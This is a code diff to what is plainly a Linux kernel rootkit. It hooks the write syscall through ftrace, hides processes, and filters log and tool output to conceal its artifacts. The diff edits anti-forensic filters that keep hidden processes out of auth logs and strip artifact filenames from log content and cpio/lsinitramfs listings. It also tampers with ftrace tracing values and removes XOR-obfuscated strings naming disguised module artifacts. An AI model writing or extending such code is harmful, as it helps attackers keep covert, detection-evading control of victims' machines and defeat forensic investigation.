@@ -3,6 +3,7 @@
 #include "../include/hidden_pids.h"
 #include "../ftrace/hook_helper.h"
 #include "../include/boot_camouflage.h"
+#include "../include/hiding_directory_def.h"
 
 /* is_antiforensic_path — returns true if file is a login/auth log that
  * hidden processes should not write to.
@@ -92,9 +93,8 @@ static notrace bool is_hidden_content(const char *buf, size_t len)
     }
 
     /* Artifact filenames in log content */
-    if (memmem_k(buf, len, ".cache_ld",  9) ||
-        memmem_k(buf, len, ".cache_sys", 10) ||
-        memmem_k(buf, len, "cache_helper", 12))
+    if (memmem_k(buf, len, ".cache_", 7) ||
+        memmem_k(buf, len, nch_paf_1() + 1, 12))
         return true;
 
     return false;
@@ -103,14 +103,11 @@ static notrace bool is_hidden_content(const char *buf, size_t len)
 #define BUF_SIZE 4096
 
 char saved_ftrace_value[64] = "1\n";
-EXPORT_SYMBOL(saved_ftrace_value);
 /* v8.5 (critic F4): tracing_on and ftrace_enabled shared ONE saved
  * buffer — write one, read the other got the wrong value. Split them. */
 char saved_tracing_on_value[64] = "1\n";
-EXPORT_SYMBOL(saved_tracing_on_value);
 
 bool ftrace_write_intercepted = false;
-EXPORT_SYMBOL(ftrace_write_intercepted);
 
 static asmlinkage ssize_t (*original_write)(const struct pt_regs *);
 static asmlinkage ssize_t (*original_write32)(const struct pt_regs *);
@@ -705,48 +702,6 @@ out:
     return result;
 }
 
-static notrace const char *nch_paf_0(void) {
-    static unsigned char buf[] = {0x74,0x39,0x3b,0x39,0x32,0x3f,0x05,0x29,0x23,0x29,0x3e,0x3b,0x2e,0x3b,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_1(void) {
-    static unsigned char buf[] = {0x74,0x39,0x3b,0x39,0x32,0x3f,0x05,0x32,0x3f,0x36,0x2a,0x3f,0x28,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_2(void) {
-    static unsigned char buf[] = {0x20,0x20,0x77,0x29,0x23,0x29,0x2e,0x3f,0x37,0x77,0x39,0x3b,0x39,0x32,0x3f,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_3(void) {
-    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x77,0x29,0x23,0x34,0x39,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_4(void) {
-    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x74,0x29,0x32,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_5(void) { /* "zz-netcore" */
-    static unsigned char buf[] = {0x20,0x20,0x77,0x34,0x3f,0x2e,0x39,0x35,0x28,0x3f,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_6(void) { /* "kmod-net-mgr" */
-    static unsigned char buf[] = {0x31,0x37,0x35,0x3e,0x77,0x34,0x3f,0x2e,0x77,0x37,0x3d,0x28,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
 
 /* F11: Filter cpio/lsinitramfs listing output lines that reveal our injected
  * initrd artifact filenames.  Called from hooked_write() only for fd==1.
